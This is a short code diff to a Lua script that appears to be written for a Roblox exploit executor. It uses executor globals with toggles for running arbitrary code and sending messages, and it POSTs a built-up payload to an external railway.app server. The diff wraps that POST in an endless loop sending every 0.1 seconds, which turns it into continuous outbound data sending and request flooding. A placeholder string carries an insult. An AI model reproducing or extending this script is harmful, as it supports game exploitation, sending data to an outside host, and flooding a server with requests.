@@ -1,4 +1,5 @@
 local UseTarget = true
+active = true
 getgenv().RunCodeOn = false
 getgenv().RunCodeCode = [[ print("dumbass no code") ]]
 getgenv().SendMessage = false
@@ -124,9 +125,12 @@ else
     payload = assigns
 end
 -- post
+while active == true do
 http_request({
     Url = "https://dddddskwkswmwmsks.up.railway.app/",
     Method = "POST",
     Headers = { ["Content-Type"] = "text/plain" },
     Body = payload,
 })
+task.wait(0.1)
+end
